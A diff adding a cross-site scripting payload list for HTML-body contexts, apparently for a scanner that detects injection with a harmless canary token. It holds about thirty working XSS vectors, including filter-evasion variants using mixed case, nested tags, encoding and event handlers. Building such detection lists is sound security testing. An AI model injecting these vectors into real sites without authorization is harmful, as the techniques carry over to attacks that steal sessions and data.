@@ -1,0 +1,33 @@
+# HTML-body context payloads — value lands between tags in the response body.
+# __CANARY__ is replaced per run with the unique canary token (e.g. cbbx9f3ac2d1e4).
+# Execution signal: document.title becomes the canary, the console carries it, or the hooked window.__cbbx sink fires.
+# Canary-only: no exfiltration, no external fetch, no alert().
+# Extended with canary-adapted variants from AlbusSec Penetration-List XSS Levels 1-3 (basic / filter-evasion / advanced contexts).
+<svg onload=document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")>
+<img src=x onerror=document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")>
+<script>document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")</script>
+<details open ontoggle=document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")>
+<input autofocus onfocus=document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")>
+<svg><animate onbegin=document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__") attributeName=x dur=1s>
+<ScRiPt>document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")</ScRiPt>
+<svg onload="console.log('__CANARY__'),window.__cbbx&&window.__cbbx('__CANARY__')">
+<math><mtext><svg onload=document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")>
+<body onload=document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")>
+<image src=x onerror=document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")>
+<audio src=x onerror=document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")>
+<video src=x onerror=document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")>
+<iframe srcdoc="<svg onload=document.title='__CANARY__',window.__cbbx&&window.__cbbx('__CANARY__')>">
+<object data="data:text/html,<svg onload=document.title='__CANARY__',window.__cbbx&&window.__cbbx('__CANARY__')>">
+<embed src="data:text/html,<svg onload=document.title='__CANARY__',window.__cbbx&&window.__cbbx('__CANARY__')>">
+<svg><script>document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")</script>
+<style></style><img src=x onerror=document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")>
+<!--><img src=x onerror=document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")>
+%253Cscript%253Edocument.title='__CANARY__',window.__cbbx&&window.__cbbx('__CANARY__')%253C%252Fscript%253E
+<marquee onstart=document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")>x</marquee>
+</title><script>document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")</script>
+<scr<script>ipt>document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")</scr</script>ipt>
+<style>@keyframes x{}</style><tt style="animation-name:x" onanimationstart="document.title='__CANARY__',window.__cbbx&&window.__cbbx('__CANARY__')"></tt>
+&#60;svg onload=document.title='__CANARY__',window.__cbbx&&window.__cbbx('__CANARY__')&#62;
+<<svg onload=document.title='__CANARY__',window.__cbbx&&window.__cbbx('__CANARY__')>
+# SVG animation-event payload (MyuriKanao src-hunter-skill 11-bypass.md): <set onbegin> fires like <animate onbegin>.
+<svg><set onbegin=document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__") attributeName=x dur=1s>
